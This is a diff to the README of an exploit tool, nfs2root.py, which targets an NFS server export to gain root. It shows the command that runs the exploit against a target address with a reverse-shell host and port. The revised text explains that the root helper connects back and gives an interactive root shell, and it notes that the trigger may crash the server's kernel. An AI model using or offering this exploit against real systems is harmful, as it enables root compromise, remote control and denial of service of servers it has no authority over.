@@ -41,14 +41,15 @@ back the research logs.
 
 ```sh
 ./nfs2root.py 10.0.3.50 --export /export/nfs \
-  --payload shell --shell-host 198.51.100.7 --shell-port 4444 --shell-interactive
+  --shell-host 198.51.100.7 --shell-port 4444
 ```
 
-The harness binds `<shell-port>` and writes `<shell-host> <shell-port>` into
-the export (`.tf_shell` next to the helper); the root helper reads it and
-connects back. No SSH, no local file to prepare on the server.
-`--shell-interactive` relays the shell to your terminal; without it the run
-only probes `uid=0` and reports.
+`--shell-host` is the address the server can reach (your machine), and
+`--shell-port` the local listener. Giving both is all it takes: the run listens
+on that port, writes `<shell-host> <shell-port>` into the export (`.tf_shell`
+next to the helper), the root helper reads it, connects back, and the exploit
+drops you into the interactive root shell. No SSH, no separate `nc`, no file to
+prepare on the server.
 
 Caveat: the trigger can trip a `list_del` BUG in `nfsd4_conn_lost` that takes
 down the only vCPU, so the shell may be short-lived. A surviving setup was
